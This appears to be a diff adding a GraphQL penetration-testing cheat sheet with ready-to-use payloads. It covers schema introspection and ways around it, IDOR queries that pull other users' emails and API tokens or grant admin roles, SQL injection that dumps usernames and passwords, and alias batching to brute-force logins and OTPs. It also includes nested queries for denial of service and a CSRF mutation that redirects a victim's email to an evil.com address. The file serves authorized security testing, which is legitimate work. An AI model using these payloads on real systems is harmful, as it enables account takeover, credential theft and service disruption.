@@ -1,0 +1,56 @@
+# GraphQL Attacks — discovery, introspection, authz, injection, DoS
+# Common endpoints: /graphql /graphiql /v1/graphql /api/graphql /query /gql
+#   /graphql/console /playground /subscriptions /.netlify/functions/graphql
+# Tools: graphw00f (fingerprint), clairvoyance (schema w/o introspection),
+#   graphql-cop, InQL (Burp), nuclei graphql templates. Authorized targets only.
+
+# ── 1. Introspection (full schema dump) ───────────────────────────────────────
+{"query":"{__schema{types{name,fields{name,args{name,type{name}}}}}}"}
+# Full introspection query:
+{"query":"query IntrospectionQuery{__schema{queryType{name}mutationType{name}subscriptionType{name}types{...FullType}directives{name locations args{...InputValue}}}}fragment FullType on __Type{kind name fields(includeDeprecated:true){name args{...InputValue}type{...TypeRef}}inputFields{...InputValue}interfaces{...TypeRef}enumValues(includeDeprecated:true){name}possibleTypes{...TypeRef}}fragment InputValue on __InputValue{name type{...TypeRef}defaultValue}fragment TypeRef on __Type{kind name ofType{kind name ofType{kind name ofType{kind name}}}}"}
+# Field suggestion leak (even with introspection OFF — error messages suggest fields):
+{"query":"{ usr }"}     # → "Did you mean 'user'?"  (clairvoyance abuses this)
+
+# ── 2. Introspection-disabled bypass ──────────────────────────────────────────
+# GET instead of POST:      /graphql?query={__schema{types{name}}}
+# newline/obfuscation:      {"query":"\n{__schema\n{types{name}}}"}
+# alternate content-types / x-www-form-urlencoded body
+# clairvoyance -o schema.json -w wordlist https://target/graphql
+
+# ── 3. Authorization / IDOR (BOLA) via node & field access ────────────────────
+{"query":"{ user(id:2){ id email role apiToken } }"}            # other user's data
+{"query":"{ node(id:\"VXNlcjoy\"){ ... on User { email } } }"}   # relay global IDs (base64)
+{"query":"{ users{ edges{ node{ id email isAdmin } } } }"}       # list all
+# Try mutations you shouldn't reach:
+{"query":"mutation{ updateUser(id:2,input:{role:\"admin\"}){ id role } }"}
+{"query":"mutation{ deleteUser(id:2){ ok } }"}
+# Access control is often per-resolver — a field restricted on one path may be
+# exposed on another (via node(), a nested edge, or a different query root).
+
+# ── 4. Injection through arguments (SQLi / NoSQLi / cmd pass-through) ─────────
+{"query":"{ user(id:\"1' OR '1'='1\"){ name } }"}
+{"query":"{ product(name:\"x' UNION SELECT username,password FROM users-- \"){ id } }"}
+{"query":"{ search(filter:{name:{_eq:\"x\"}}){ id } }"}          # Hasura-style operator abuse
+
+# ── 5. Batching / aliasing (rate-limit & brute-force bypass) ──────────────────
+# Alias the same field many times in ONE request (bypasses per-request limits):
+{"query":"{ a:login(user:\"admin\",pass:\"1\"){token} b:login(user:\"admin\",pass:\"2\"){token} c:login(user:\"admin\",pass:\"3\"){token} }"}
+# JSON array batching (if supported):
+[{"query":"mutation{login(u:\"admin\",p:\"a\"){t}}"},{"query":"mutation{login(u:\"admin\",p:\"b\"){t}}"}]
+# Abuse for 2FA/OTP brute force, coupon redemption, voting, etc.
+
+# ── 6. DoS — query depth / breadth / circular (report if in scope) ────────────
+{"query":"{ a{ b{ a{ b{ a{ b{ a{ b } } } } } } } }"}           # deeply nested circular
+# __typename flooding, huge alias counts, expensive resolvers → amplification.
+
+# ── 7. CSRF on GraphQL (if GET or non-JSON content-type accepted) ─────────────
+# /graphql?query=mutation{updateEmail(email:"a@evil.com"){ok}}     (GET mutation!)
+# text/plain POST smuggling a JSON query (no preflight) — see csrf.txt
+
+# ── 8. Info leak via errors / debug ───────────────────────────────────────────
+# Malformed queries → stack traces, resolver paths, backend type (graphw00f),
+# internal field names. Check "extensions" in error responses for debug data.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Prove access to data/mutations you shouldn't have (cross-user, admin-only),
+# or a working injection. Introspection ON alone = informational, not a bounty.
